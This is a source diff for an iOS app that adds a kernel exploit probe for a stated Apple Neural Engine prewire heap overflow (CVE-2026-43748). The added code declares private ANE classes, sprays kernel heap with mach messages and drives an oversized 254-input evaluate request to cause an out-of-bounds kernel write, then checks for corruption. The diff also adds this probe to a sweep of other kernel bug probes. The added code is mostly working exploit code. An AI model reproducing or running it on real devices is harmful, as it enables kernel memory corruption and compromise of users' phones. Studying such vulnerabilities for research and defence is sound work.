@@ -24,6 +24,8 @@
 #include <sys/mount.h>
 #include <setjmp.h>
 #include <stdarg.h>
+#include <dlfcn.h>
+#include <mach/mach_error.h>
 #import <VideoToolbox/VideoToolbox.h>
 #import <CoreMedia/CoreMedia.h>
 #import <CoreVideo/CoreVideo.h>
@@ -2233,6 +2235,303 @@ static void keystore_probe(void)
     sum_line("keystore: done live=%d", live);
 }
 
+// ===== CVE-2026-43748 H11ANEInDirectPathClient prewire heap overflow =====
+// ANE_ProgramCheckandPrewireBuffers_gated allocs a 0x820B buffer for
+// ANEProgramPrewireMemoryMapRequest but the descriptor loop accepts up to
+// 0xff buffers (kANEMaxBuffers) while the entry table only holds 0x80
+// x 0x10B records -> up to ~0x7f0B OOB kernel heap write (kalloc.3072).
+// Public iOS PoC: vschko/CaseStudies/CVE-2026-43748 - 254-input MIL model
+// compiled via private AppleNeuralEngine.framework, then
+// doEvaluateDirectWithModel triggers the prewire path. H11ANEIn type=1
+// opens with no entitlement on iOS 18.7.8 (R8 census).
+#define ANE_IN_COUNT    254u
+#define ANE_IN_SURF     602112u
+#define ANE_OUT_SURF    0x4000u
+#define ANE_DRAIN_CNT   1024u
+#define ANE_PAIR_CNT    1024u
+#define ANE_PAYLOAD     0xb80u
+#define ANE_EVAL_ITERS  40u
+#define ANE_MODEL_KEY   "XVRC27/mach_msg_min/model.anehash"
+
+@interface _ANEModel : NSObject
++ (id)modelAtURLWithSourceURL:(id)modelURL sourceURL:(id)sourceURL key:(id)key cacheURLIdentifier:(id)cacheURLIdentifier;
+- (unsigned long long)programHandle;
+- (id)getCacheURLIdentifier;
+@end
+
+@interface _ANEClient : NSObject
++ (id)sharedConnection;
+- (BOOL)compileModel:(id)model options:(id)options qos:(unsigned)qos error:(NSError **)error;
+- (BOOL)doLoadModel:(id)model options:(id)options qos:(unsigned)qos error:(NSError **)error;
+- (BOOL)doEvaluateDirectWithModel:(id)model options:(id)options request:(id)request qos:(unsigned)qos error:(NSError **)error;
+@end
+
+@interface _ANEIOSurfaceObject : NSObject
++ (id)objectWithIOSurface:(IOSurfaceRef)surface;
+@end
+
+@interface _ANERequest : NSObject
++ (id)requestWithInputs:(id)inputs inputIndices:(id)inputIndices outputs:(id)outputs outputIndices:(id)outputIndices procedureIndex:(id)procedureIndex;
+- (BOOL)validate;
+@end
+
+typedef struct { mach_port_t hole, victim; } ane_pair_t;
+typedef struct { mach_msg_header_t hdr; uint8_t bytes[]; } ane_msg_t;
+
+static IOSurfaceRef ane_make_surface(size_t size, uint8_t fill) {
+    NSDictionary *props = @{
+        (id)kIOSurfaceWidth: @(size / 4),
+        (id)kIOSurfaceHeight: @1,
+        (id)kIOSurfaceBytesPerElement: @4,
+        (id)kIOSurfaceBytesPerRow: @(size),
+        (id)kIOSurfaceAllocSize: @(size)
+    };
+    IOSurfaceRef s = IOSurfaceCreate((__bridge CFDictionaryRef)props);
+    if (!s) { printf("[i] ane: IOSurfaceCreate failed\n"); return NULL; }
+    IOSurfaceLock(s, 0, NULL);
+    memset(IOSurfaceGetBaseAddress(s), fill, IOSurfaceGetAllocSize(s));
+    IOSurfaceUnlock(s, 0, NULL);
+    return s;
+}
+
+static void ane_fill_payload(uint8_t *p, uint32_t index, uint32_t role) {
+    for (size_t i = 0; i < ANE_PAYLOAD; i++)
+        p[i] = (uint8_t)(0xa5u ^ (uint8_t)(index * 17u) ^
+                         (uint8_t)(role * 0x31u) ^ (uint8_t)(i * 13u));
+    uint64_t magic = role ? 0x5649435458563237ULL : 0x484f4c4558563237ULL;
+    uint64_t marker = 0x4141414141414141ULL;
+    uint64_t len = ANE_PAYLOAD;
+    memcpy(p + 0x00, &magic, sizeof(magic));
+    memcpy(p + 0x08, &index, sizeof(index));
+    memcpy(p + 0x0c, &role, sizeof(role));
+    memcpy(p + 0x10, &len, sizeof(len));
+    memcpy(p + 0x18, &marker, sizeof(marker));
+}
+
+static mach_port_t ane_make_port(void) {
+    mach_port_t port = MACH_PORT_NULL;
+    if (mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &port) != KERN_SUCCESS)
+        return MACH_PORT_NULL;
+    mach_port_insert_right(mach_task_self(), port, port, MACH_MSG_TYPE_MAKE_SEND);
+    return port;
+}
+
+static void ane_send_msg(mach_port_t port, uint32_t index, uint32_t role) {
+    size_t msg_size = sizeof(ane_msg_t) + ANE_PAYLOAD;
+    ane_msg_t *msg = calloc(1, msg_size);
+    if (!msg) return;
+    msg->hdr.msgh_bits = MACH_MSGH_BITS(MACH_MSG_TYPE_COPY_SEND, 0);
+    msg->hdr.msgh_size = (mach_msg_size_t)msg_size;
+    msg->hdr.msgh_remote_port = port;
+    msg->hdr.msgh_id = (mach_msg_id_t)(0x58560000u | ((role & 0xffu) << 8) | (index & 0xffu));
+    ane_fill_payload(msg->bytes, index, role);
+    kern_return_t kr = mach_msg(&msg->hdr, MACH_SEND_MSG, (mach_msg_size_t)msg_size,
+                                0, MACH_PORT_NULL, MACH_MSG_TIMEOUT_NONE, MACH_PORT_NULL);
+    free(msg);
+    if (kr != MACH_MSG_SUCCESS)
+        printf("[i] ane: msg send kr=0x%x\n", kr);
+}
+
+static kern_return_t ane_recv_msg(mach_port_t port, uint8_t *payload) {
+    size_t msg_size = sizeof(ane_msg_t) + ANE_PAYLOAD + sizeof(mach_msg_max_trailer_t) + 0x100;
+    ane_msg_t *msg = calloc(1, msg_size);
+    if (!msg) return KERN_FAILURE;
+    kern_return_t kr = mach_msg(&msg->hdr, MACH_RCV_MSG | MACH_RCV_TIMEOUT, 0,
+                                (mach_msg_size_t)msg_size, port, 1000, MACH_PORT_NULL);
+    if (kr == MACH_MSG_SUCCESS && payload) {
+        if (msg->hdr.msgh_size < sizeof(mach_msg_header_t) + ANE_PAYLOAD)
+            kr = MACH_RCV_TOO_LARGE;
+        else
+            memcpy(payload, msg->bytes, ANE_PAYLOAD);
+    }
+    free(msg);
+    return kr;
+}
+
+static ane_pair_t *ane_spray(void) {
+    mach_port_t *drain = calloc(ANE_DRAIN_CNT, sizeof(*drain));
+    ane_pair_t *pairs = calloc(ANE_PAIR_CNT, sizeof(*pairs));
+    if (!drain || !pairs) return NULL;
+    printf("[i] ane: drain live mach-msg=%u\n", ANE_DRAIN_CNT);
+    for (uint32_t i = 0; i < ANE_DRAIN_CNT; i++) {
+        drain[i] = ane_make_port();
+        if (drain[i] == MACH_PORT_NULL) break;
+        ane_send_msg(drain[i], i, 2);
+    }
+    printf("[i] ane: spray mach-msg pairs=%u payload=0x%x\n", ANE_PAIR_CNT, ANE_PAYLOAD);
+    for (uint32_t i = 0; i < ANE_PAIR_CNT; i++) {
+        pairs[i].hole = ane_make_port();
+        pairs[i].victim = ane_make_port();
+        if (pairs[i].hole == MACH_PORT_NULL || pairs[i].victim == MACH_PORT_NULL) {
+            pairs[i].hole = pairs[i].victim = MACH_PORT_NULL;
+            continue;
+        }
+        ane_send_msg(pairs[i].hole, i, 0);
+        ane_send_msg(pairs[i].victim, i, 1);
+    }
+    printf("[i] ane: free holes\n");
+    for (uint32_t i = 0; i < ANE_PAIR_CNT; i++) {
+        if (pairs[i].hole == MACH_PORT_NULL) continue;
+        kern_return_t kr = ane_recv_msg(pairs[i].hole, NULL);
+        if (kr != MACH_MSG_SUCCESS)
+            printf("[i] ane: hole recv %u kr=0x%x\n", i, kr);
+    }
+    sync();
+    return pairs;
+}
+
+static int ane_scan(ane_pair_t *pairs) {
+    uint8_t *expected = malloc(ANE_PAYLOAD), *actual = malloc(ANE_PAYLOAD);
+    int hit = 0;
+    for (uint32_t i = 0; i < ANE_PAIR_CNT && !hit; i++) {
+        if (pairs[i].victim == MACH_PORT_NULL) continue;
+        kern_return_t kr = ane_recv_msg(pairs[i].victim, actual);
+        if (kr != MACH_MSG_SUCCESS) {
+            printf("[i] ane: victim %u recv kr=0x%x\n", i, kr);
+            continue;
+        }
+        ane_fill_payload(expected, i, 1);
+        size_t first = SIZE_MAX, changed = 0;
+        for (size_t j = 0; j < ANE_PAYLOAD; j++) {
+            if (actual[j] != expected[j]) {
+                if (first == SIZE_MAX) first = j;
+                changed++;
+            }
+        }
+        if (first != SIZE_MAX) {
+            printf("[i] ane: HIT victim=%u first_diff=0x%zx changed=%zu\n",
+                   i, first, changed);
+            for (size_t off = first & ~(size_t)0xf;
+                 off < (first & ~(size_t)0xf) + 0x40; off += 0x10) {
+                printf("  %04zx:", off);
+                for (size_t k = 0; k < 0x10; k++) printf(" %02x", actual[off + k]);
+                printf("\n");
+            }
+            hit = 1;
+        }
+    }
+    free(expected); free(actual);
+    return hit ? 0 : 2;
+}
+
+static void ane_prewire_probe(void)
+{
+    printf("[i] ane: CVE-2026-43748 H11ANEIn prewire overflow probe start\n");
+    sum_line("ane: prewire probe start");
+
+    static const char *fw_paths[] = {
+        "/System/Library/PrivateFrameworks/AppleNeuralEngine.framework/AppleNeuralEngine",
+        "/System/PrivateFrameworks/AppleNeuralEngine.framework/AppleNeuralEngine",
+    };
+    void *fw = NULL;
+    for (unsigned i = 0; i < sizeof(fw_paths)/sizeof(fw_paths[0]); i++) {
+        fw = dlopen(fw_paths[i], RTLD_NOW | RTLD_GLOBAL);
+        if (fw) { printf("[i] ane: dlopen %s -> %p\n", fw_paths[i], fw); break; }
+    }
+    if (!fw) { printf("[i] ane: dlopen AppleNeuralEngine failed: %s\n", dlerror());
+               sum_line("ane: framework dlopen failed"); return; }
+
+    Class model_cls = NSClassFromString(@"_ANEModel");
+    Class client_cls = NSClassFromString(@"_ANEClient");
+    Class surf_cls   = NSClassFromString(@"_ANEIOSurfaceObject");
+    Class req_cls    = NSClassFromString(@"_ANERequest");
+    if (!model_cls || !client_cls || !surf_cls || !req_cls) {
+        printf("[i] ane: missing ANE classes model=%p client=%p surf=%p req=%p\n",
+               model_cls, client_cls, surf_cls, req_cls);
+        sum_line("ane: missing ANE classes - dead end");
+        return;
+    }
+    printf("[i] ane: ANE classes resolved\n");
+
+    NSString *model_path = [NSBundle mainBundle].resourcePath;
+    model_path = [model_path stringByAppendingPathComponent:@"model"];
+    NSFileManager *fm = [NSFileManager defaultManager];
+    BOOL is_dir = NO;
+    if (![fm fileExistsAtPath:[model_path stringByAppendingPathComponent:@"model.mil"]
+                    isDirectory:&is_dir] ||
+        ![fm fileExistsAtPath:[model_path stringByAppendingPathComponent:@"options.plist"]] ||
+        ![fm fileExistsAtPath:[model_path stringByAppendingPathComponent:@"weights1.bin"]]) {
+        printf("[i] ane: model files missing under %s\n", model_path.UTF8String);
+        sum_line("ane: model files missing");
+        return;
+    }
+    printf("[i] ane: model dir=%s\n", model_path.UTF8String);
+
+    NSURL *model_url = [NSURL fileURLWithPath:model_path isDirectory:YES];
+    NSDictionary *opts = @{
+        @"kANEFModelCacheIdentifierUsingSourceURLKey": @YES,
+        @"kANEFCompilationInitiatedByE5MLKey": @YES,
+        @"kANEFCompilerOptionsFilenameKey": @"options.plist",
+        @"kANEFModelType": @"kANEFModelMIL",
+        @"kANEFNetPlistFilenameKey": @"model.mil",
+    };
+    id client = [client_cls sharedConnection];
+    id model = [model_cls modelAtURLWithSourceURL:model_url
+                                       sourceURL:model_url
+                                             key:[NSString stringWithUTF8String:ANE_MODEL_KEY]
+                            cacheURLIdentifier:nil];
+    NSError *err = nil;
+    BOOL ok = [client compileModel:model options:opts qos:2 error:&err];
+    printf("[i] ane: compile ok=%d err=%s\n", ok,
+           err ? err.description.UTF8String : "<nil>");
+    if (err) { sum_line("ane: compile err %s", err.description.UTF8String); return; }
+    ok = [client doLoadModel:model options:opts qos:2 error:&err];
+    unsigned long long handle = (unsigned long long)[model programHandle];
+    printf("[i] ane: load ok=%d handle=0x%llx err=%s\n", ok, handle,
+           err ? err.description.UTF8String : "<nil>");
+    if (err || handle == 0) {
+        sum_line("ane: load failed err=%s", err ? err.description.UTF8String : "zero handle");
+        return;
+    }
+
+    // build request: ANE_IN_COUNT IOSurface inputs (each >512K -> the
+    // prewire table needs 254 x 0x10B entries = 0xfe0B > 0x820 alloc)
+    @autoreleasepool {
+        NSMutableArray *inputs = [NSMutableArray arrayWithCapacity:ANE_IN_COUNT];
+        NSMutableArray *iidx = [NSMutableArray arrayWithCapacity:ANE_IN_COUNT];
+        NSMutableArray *outputs = [NSMutableArray arrayWithCapacity:1];
+        NSMutableArray *oidx = [NSMutableArray arrayWithCapacity:1];
+        for (uint32_t i = 0; i < ANE_IN_COUNT; i++) {
+            IOSurfaceRef s = ane_make_surface(ANE_IN_SURF, (uint8_t)(0x41 + (i & 0xf)));
+            if (!s) { printf("[i] ane: input surface %u failed\n", i); break; }
+            [inputs addObject:[surf_cls objectWithIOSurface:s]];
+            [iidx addObject:@(i)];
+        }
+        IOSurfaceRef os = ane_make_surface(ANE_OUT_SURF, 0x61);
+        [outputs addObject:[surf_cls objectWithIOSurface:os]];
+        [oidx addObject:@0];
+        id request = [req_cls requestWithInputs:inputs inputIndices:iidx
+                                        outputs:outputs outputIndices:oidx
+                                  procedureIndex:@0];
+        BOOL valid = [request respondsToSelector:@selector(validate)] ? [request validate] : NO;
+        printf("[i] ane: request inputs=%lu validate=%d\n",
+               (unsigned long)inputs.count, valid);
+        if (inputs.count < ANE_IN_COUNT || !valid) {
+            sum_line("ane: request build failed inputs=%lu valid=%d",
+                     (unsigned long)inputs.count, valid);
+            return;
+        }
+
+        // spray kalloc.3072 neighbours, then hammer evaluate
+        ane_pair_t *pairs = ane_spray();
+        for (uint32_t it = 0; it < ANE_EVAL_ITERS; it++) {
+            NSError *eerr = nil;
+            BOOL eok = [client doEvaluateDirectWithModel:model options:@{}
+                                                 request:request qos:2 error:&eerr];
+            printf("[i] ane: eval it=%u ok=%d err=%s\n", it, eok,
+                   eerr ? eerr.description.UTF8String : "<nil>");
+            fflush(stdout);
+            usleep(50000);
+        }
+        if (pairs) {
+            int sret = ane_scan(pairs);
+            sum_line("ane: scan ret=%d - %s", sret,
+                     sret == 0 ? "CORRUPTION HIT" : "no corruption seen");
+        }
+        sum_line("ane: probe done - kernel alive");
+    }
+}
+
 @interface RootVC : UIViewController
 - (void)copyLog;
 - (UIButton *)roundedButton:(NSString *)t color:(UIColor *)c frame:(CGRect)f;
@@ -2363,6 +2662,7 @@ static void keystore_probe(void)
         SWEEP_PHASE(jpeg_uaf_probe);    // 43816 async+close UAF - BEFORE fuzz wedges queue
         SWEEP_PHASE(jpeg_fuzz43816);    // 43816 field/bufsize/jpegmut/churn fuzz
         SWEEP_PHASE(ave2uc_probe);      // 64747 AppleAVE2 LRB 32-bit overflow - BEFORE necp
+        SWEEP_PHASE(ane_prewire_probe); // 43748 H11ANEIn prewire OOB heap write - may panic
         SWEEP_PHASE(necp_uaf_probe);    // 43778 NECP flow_registration dual-free race - LAST, may panic
 #undef SWEEP_PHASE
         sum_line("=== SWEEP COMPLETE - kernel alive ===");
